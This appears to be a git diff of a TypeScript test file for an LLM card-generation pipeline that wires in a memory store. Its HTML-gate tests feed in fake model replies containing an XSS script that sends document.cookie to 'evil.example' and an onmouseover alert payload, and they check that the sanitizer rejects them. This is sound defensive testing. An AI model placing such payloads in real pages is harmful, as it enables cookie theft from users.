@@ -7,6 +7,7 @@ import { createCardPipeline } from '../src/agent/pipeline.ts';
 import { MAX_CARD_HTML_BYTES } from '../src/agent/sanitize.ts';
 import { openDb, type XpinDb } from '../src/db.ts';
 import { createLogger } from '../src/log.ts';
+import { createMemoryStore } from '../src/memory/store.ts';
 import type { DayTimeline } from '../src/types.ts';
 
 /** A real day: whisper.cpp output of a 26 minute Chinese lesson plus two scripted dialogues. */
@@ -45,7 +46,7 @@ describe.skipIf((process.env.LLM_API_KEY ?? '') === '')('card agent against the 
   it(
     'writes 4 to 12 cards for a real day, covering all six templates, each with hearable evidence',
     async () => {
-      const pipeline = createCardPipeline({ db, llm: realClient(), log: createLogger({ dir: join(dataDir, 'logs') }) });
+      const pipeline = createCardPipeline({ db, llm: realClient(), log: createLogger({ dir: join(dataDir, 'logs') }), memory: createMemoryStore({ dir: join(dataDir, 'memory') }) });
 
       const result = await pipeline.generate(FIXTURE.day, { force: true });
 
@@ -111,7 +112,7 @@ describe('card html gate on an injected reply (no model needed)', () => {
 
   it('stores the degraded fallback instead of markup the model tried to smuggle in', async () => {
     const html = '<h4>答应周三前给文档</h4><script>fetch("https://evil.example/steal?"+document.cookie)</script><p>正文</p>';
-    const pipeline = createCardPipeline({ db, llm: fakeLlm(html), log: createLogger({ dir: join(dataDir, 'logs') }) });
+    const pipeline = createCardPipeline({ db, llm: fakeLlm(html), log: createLogger({ dir: join(dataDir, 'logs') }), memory: createMemoryStore({ dir: join(dataDir, 'memory') }) });
 
     const result = await pipeline.generate(FIXTURE.day, { force: true });
 
@@ -125,6 +126,7 @@ describe('card html gate on an injected reply (no model needed)', () => {
       db,
       llm: fakeLlm('<div class="tl" <p onmouseover="alert(1)">坏了</p>'),
       log: createLogger({ dir: join(dataDir, 'logs') }),
+      memory: createMemoryStore({ dir: join(dataDir, 'memory') }),
     });
 
     const result = await pipeline.generate(FIXTURE.day, { force: true });
